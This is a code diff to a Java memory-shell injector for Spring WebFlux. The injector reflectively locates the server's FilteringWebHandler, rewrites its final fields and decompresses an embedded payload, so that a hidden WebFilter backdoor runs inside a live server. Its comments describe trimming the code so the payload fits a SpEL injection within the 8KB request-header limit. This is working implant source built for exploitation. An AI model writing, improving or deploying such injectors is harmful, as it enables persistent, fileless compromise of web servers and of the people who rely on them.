@@ -1,11 +1,11 @@
 package com.reajason.javaweb.memshell.injector.springwebflux;
 
+import org.springframework.util.StreamUtils;
 import org.springframework.web.server.WebFilter;
 import org.springframework.web.server.handler.DefaultWebFilterChain;
 import org.springframework.web.server.handler.FilteringWebHandler;
 
 import java.io.ByteArrayInputStream;
-import java.io.ByteArrayOutputStream;
 import java.io.IOException;
 import java.lang.reflect.Field;
 import java.lang.reflect.Method;
@@ -49,15 +49,15 @@ public class SpringWebFluxWebFilterInjector {
                 // Boot 2.0 ~ 2.2 的 HttpHandler 是 ServerManager（字段 handler），
                 // 2.3+ 是 DelayedInitializationHttpHandler（字段 delegate），
                 // 再往下才是 HttpWebHandlerAdapter / ExceptionHandlingWebHandler / FilteringWebHandler
-                return (FilteringWebHandler) findWebHandler(httpHandler, "FilteringWebHandler");
+                return (FilteringWebHandler) findWebHandler(httpHandler);
             }
         }
         return null;
     }
 
-    private Object findWebHandler(Object handler, String className) throws Exception {
+    private Object findWebHandler(Object handler) throws Exception {
         while (handler != null) {
-            if (handler.getClass().getName().contains(className)) {
+            if (handler.getClass().getName().contains("FilteringWebHandler")) {
                 return handler;
             }
             try {
@@ -130,12 +130,9 @@ public class SpringWebFluxWebFilterInjector {
 
     public void setFinalField(Object obj, String fieldName, Object value) throws Exception {
         Field field = getField(obj.getClass(), fieldName);
-        Class<?> unsafeClass = Class.forName("sun.misc.Unsafe");
-        java.lang.reflect.Field unsafeField = unsafeClass.getDeclaredField("theUnsafe");
-        unsafeField.setAccessible(true);
-        Object unsafe = unsafeField.get(null);
-        Object offset = unsafe.getClass().getMethod("objectFieldOffset", Field.class).invoke(unsafe, field);
-        unsafe.getClass().getMethod("putObject", Object.class, long.class, Object.class).invoke(unsafe, obj, offset, value);
+        // JDK 8+ 都允许 setAccessible 后改写非静态 final 字段；不依赖 Unsafe 也能保持
+        // SpEL 载荷在 8KB 请求头限制内。
+        field.set(obj, value);
     }
 
     private Field getField(Class<?> clazz, String fieldName) throws NoSuchFieldException {
@@ -153,14 +150,8 @@ public class SpringWebFluxWebFilterInjector {
 
     @SuppressWarnings("all")
     public static byte[] gzipDecompress(byte[] compressedData) throws IOException {
-        try (ByteArrayOutputStream out = new ByteArrayOutputStream();
-             GZIPInputStream gzipInputStream = new GZIPInputStream(new ByteArrayInputStream(compressedData))) {
-            byte[] buffer = new byte[4096];
-            int n;
-            while ((n = gzipInputStream.read(buffer)) > 0) {
-                out.write(buffer, 0, n);
-            }
-            return out.toByteArray();
+        try (GZIPInputStream gzipInputStream = new GZIPInputStream(new ByteArrayInputStream(compressedData))) {
+            return StreamUtils.copyToByteArray(gzipInputStream);
         }
     }
 
@@ -178,6 +169,6 @@ public class SpringWebFluxWebFilterInjector {
             }
             clazz = clazz.getSuperclass();
         }
-        throw new NoSuchFieldException(obj.getClass().getName() + " Field not found: " + java.util.Arrays.toString(names));
+        throw new NoSuchFieldException(obj.getClass().getName() + " Field not found: " + names[0]);
     }
 }
